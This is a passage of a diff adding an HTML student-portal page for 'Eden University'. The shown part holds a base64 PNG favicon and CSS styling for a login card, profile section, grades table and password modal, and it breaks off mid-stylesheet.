@@ -1,0 +1,987 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Eden University — Student Portal</title>
+  <link rel="icon" type="image/png" href="data:image/png;base64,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" />
+  <style>
+    :root {
+      --primary: #1b6ca8;
+      --primary-dark: #134e7a;
+      --accent: #52a9d6;
+      --bg: #f1f5f9;
+      --card: #ffffff;
+      --text: #0f172a;
+      --muted: #475569;
+      --border: #cbd5e1;
+      --success-bg: #dcfce7;
+      --success-text: #166534;
+      --danger-bg: #fee2e2;
+      --danger-text: #991b1b;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      background-color: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Login Screen */
+    #login-screen {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+      background: linear-gradient(135deg, #e0f2fe 0%, #f1f5f9 50%, #e2e8f0 100%);
+    }
+
+    .login-card {
+      background: var(--card);
+      width: 100%;
+      max-width: 420px;
+      border-radius: 16px;
+      padding: 36px 32px;
+      box-shadow: 0 10px 30px rgba(15, 23, 42, 0.08);
+      border: 1px solid var(--border);
+      text-align: center;
+    }
+
+    .login-logo {
+      width: 120px;
+      height: 120px;
+      object-fit: contain;
+      margin: 0 auto 14px;
+      display: block;
+    }
+
+    .uni-title {
+      font-size: 1.5rem;
+      font-weight: 800;
+      color: var(--text);
+      letter-spacing: -0.02em;
+    }
+
+    .uni-tagline {
+      font-size: 0.85rem;
+      color: var(--muted);
+      margin-top: 4px;
+      margin-bottom: 26px;
+    }
+
+    .form-group {
+      text-align: left;
+      margin-bottom: 18px;
+    }
+
+    .form-group label {
+      display: block;
+      font-size: 0.85rem;
+      font-weight: 600;
+      color: #334155;
+      margin-bottom: 6px;
+    }
+
+    .form-group input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1.5px solid var(--border);
+      border-radius: 10px;
+      font-size: 0.95rem;
+      transition: border-color 0.2s, box-shadow 0.2s;
+      outline: none;
+    }
+
+    .form-group input:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(27, 108, 168, 0.15);
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: 12px 16px;
+      background: var(--primary);
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.05s;
+      margin-top: 6px;
+    }
+
+    .btn-primary:hover {
+      background: var(--primary-dark);
+    }
+
+    .btn-primary:active {
+      transform: scale(0.99);
+    }
+
+    .error-msg {
+      display: none;
+      margin-top: 14px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background: var(--danger-bg);
+      color: var(--danger-text);
+      font-size: 0.85rem;
+      font-weight: 500;
+    }
+
+    /* Dashboard Screen */
+    #dashboard-screen {
+      display: none;
+      flex: 1;
+      flex-direction: column;
+    }
+
+    header {
+      background: var(--card);
+      border-bottom: 1px solid #e2e8f0;
+      padding: 14px 28px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 12px;
+      position: sticky;
+      top: 0;
+      z-index: 10;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .brand img {
+      width: 44px;
+      height: 44px;
+      object-fit: contain;
+    }
+
+    .brand-text h1 {
+      font-size: 1.15rem;
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    .brand-text span {
+      font-size: 0.78rem;
+      color: var(--muted);
+      display: block;
+    }
+
+    .header-actions {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .btn-secondary {
+      padding: 8px 14px;
+      background: #eff6ff;
+      color: var(--primary);
+      border: 1px solid #bfdbfe;
+      border-radius: 8px;
+      font-size: 0.85rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .btn-secondary:hover {
+      background: #dbeafe;
+    }
+
+    .btn-logout {
+      padding: 8px 16px;
+      background: #f8fafc;
+      color: #334155;
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+      font-size: 0.85rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+
+    .btn-logout:hover {
+      background: #fee2e2;
+      color: #991b1b;
+      border-color: #fecaca;
+    }
+
+    main {
+      max-width: 980px;
+      width: 100%;
+      margin: 28px auto;
+      padding: 0 20px 40px;
+      display: grid;
+      gap: 24px;
+    }
+
+    /* Profile Card with Student Photo Placeholder on Top + Student Details Below */
+    .profile-hero {
+      background: var(--card);
+      border: 1px solid #e2e8f0;
+      border-radius: 16px;
+      overflow: hidden;
+      box-shadow: 0 4px 14px rgba(15, 23, 42, 0.04);
+    }
+
+    .profile-cover {
+      background: linear-gradient(135deg, var(--primary) 0%, var(--primary-dark) 100%);
+      height: 92px;
+      display: flex;
+      align-items: center;
+      justify-content: flex-end;
+      padding: 0 24px;
+    }
+
+    .status-pill {
+      background: rgba(255, 255, 255, 0.2);
+      color: #ffffff;
+      padding: 7px 14px;
+      border-radius: 999px;
+      font-size: 0.82rem;
+      font-weight: 600;
+    }
+
+    .profile-body {
+      padding: 0 28px 28px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+    }
+
+    /* Student Photo Placeholder */
+    .photo-wrapper {
+      margin-top: -58px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .photo-box {
+      width: 124px;
+      height: 124px;
+      border-radius: 50%;
+      border: 4px solid #ffffff;
+      background: #e2e8f0;
+      box-shadow: 0 6px 16px rgba(15, 23, 42, 0.14);
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      position: relative;
+      transition: transform 0.15s;
+    }
+
+    .photo-box:hover {
+      transform: scale(1.02);
+    }
+
+    .photo-box img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: none;
+    }
+
+    .photo-placeholder-content {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      color: #475569;
+      padding: 8px;
+    }
+
+    .photo-placeholder-content svg {
+      width: 38px;
+      height: 38px;
+      margin-bottom: 4px;
+      color: #64748b;
+    }
+
+    .photo-placeholder-content span {
+      font-size: 0.72rem;
+      font-weight: 700;
+      line-height: 1.2;
+    }
+
+    .btn-upload-photo {
+      padding: 6px 14px;
+      background: #f1f5f9;
+      color: var(--primary);
+      border: 1px solid #cbd5e1;
+      border-radius: 999px;
+      font-size: 0.8rem;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+
+    .btn-upload-photo:hover {
+      background: #e0f2fe;
+      border-color: #7dd3fc;
+    }
+
+    /* Details Below Photo Placeholder */
+    .student-details-grid {
+      width: 100%;
+      margin-top: 22px;
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 14px;
+      text-align: left;
+    }
+
+    .detail-box {
+      background: #f8fafc;
+      border: 1px solid #e2e8f0;
+      border-radius: 12px;
+      padding: 16px 18px;
+    }
+
+    .detail-label {
+      font-size: 0.75rem;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+      color: var(--muted);
+      font-weight: 700;
+      margin-bottom: 6px;
+    }
+
+    .detail-value {
+      font-size: 1.12rem;
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    .badge-paid {
+      display: inline-block;
+      margin-top: 6px;
+      padding: 4px 10px;
+      border-radius: 999px;
+      background: var(--success-bg);
+      color: var(--success-text);
+      font-size: 0.78rem;
+      font-weight: 700;
+    }
+
+    /* High-Clarity Results Section */
+    .results-card {
+      background: var(--card);
+      border: 2px solid #cbd5e1;
+      border-radius: 16px;
+      overflow: hidden;
+      box-shadow: 0 6px 18px rgba(15, 23, 42, 0.06);
+    }
+
+    .results-header {
+      background: #f8fafc;
+      padding: 20px 24px;
+      border-bottom: 2px solid #e2e8f0;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 12px;
+    }
+
+    .results-header-left h3 {
+      font-size: 1.25rem;
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    .results-header-left p {
+      font-size: 0.86rem;
+      color: var(--muted);
+      margin-top: 2px;
+    }
+
+    .btn-print {
+      padding: 9px 16px;
+      background: var(--primary);
+      color: #ffffff;
+      border: none;
+      border-radius: 8px;
+      font-size: 0.85rem;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .btn-print:hover {
+      background: var(--primary-dark);
+    }
+
+    .table-wrap {
+      width: 100%;
+      overflow-x: auto;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      text-align: left;
+    }
+
+    th, td {
+      padding: 16px 24px;
+      border-bottom: 1px solid #e2e8f0;
+    }
+
+    th {
+      background: #f1f5f9;
+      font-size: 0.82rem;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+      color: #334155;
+      font-weight: 800;
+    }
+
+    tbody tr:nth-child(even) {
+      background-color: #f8fafc;
+    }
+
+    tbody tr:hover {
+      background-color: #eff6ff;
+    }
+
+    tr:last-child td {
+      border-bottom: none;
+    }
+
+    .col-num {
+      width: 60px;
+      font-weight: 700;
+      color: var(--muted);
+    }
+
+    .subject-name {
+      font-size: 1.05rem;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .grade-pill {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      min-width: 58px;
+      padding: 6px 14px;
+      border-radius: 10px;
+      font-weight: 800;
+      font-size: 1.05rem;
+      letter-spacing: 0.02em;
+    }
+
+    .grade-distinction {
+      background: #dcfce7;
+      color: #14532d;
+      border: 1.5px solid #86efac;
+    }
+
+    .grade-merit {
+      background: #dbeafe;
+      color: #1e3a8a;
+      border: 1.5px solid #93c5fd;
+    }
+
+    .grade-pass {
+      background: #fef3c7;
+      color: #78350f;
+      border: 1.5px solid #fcd34d;
+    }
+
+    .remark-text {
+      font-size: 0.92rem;
+      font-weight: 700;
+      color: #166534;
+    }
+
+    .results-summary {
+      background: #f8fafc;
+      border-top: 2px solid #e2e8f0;
+      padding: 16px 24px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      font-size: 0.92rem;
+      font-weight: 700;
+      color: #1e293b;
+    }
+
+    /* Change Password Modal */
+    .modal-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.55);
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      z-index: 50;
+    }
+
+    .modal-card {
+      background: var(--card);
+      width: 100%;
+      max-width: 400px;
+      border-radius: 16px;
+      padding: 28px;
+      box-shadow: 0 20px 40px rgba(15, 23, 42, 0.2);
+      border: 1px solid #e2e8f0;
+    }
+
+    .modal-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 18px;
+    }
+
+    .modal-header h3 {
+      font-size: 1.18rem;
+      font-weight: 800;
+      color: var(--text);
+    }
+
+    .btn-close {
+      background: none;
+      border: none;
+      font-size: 1.4rem;
+      color: var(--muted);
+      cursor: pointer;
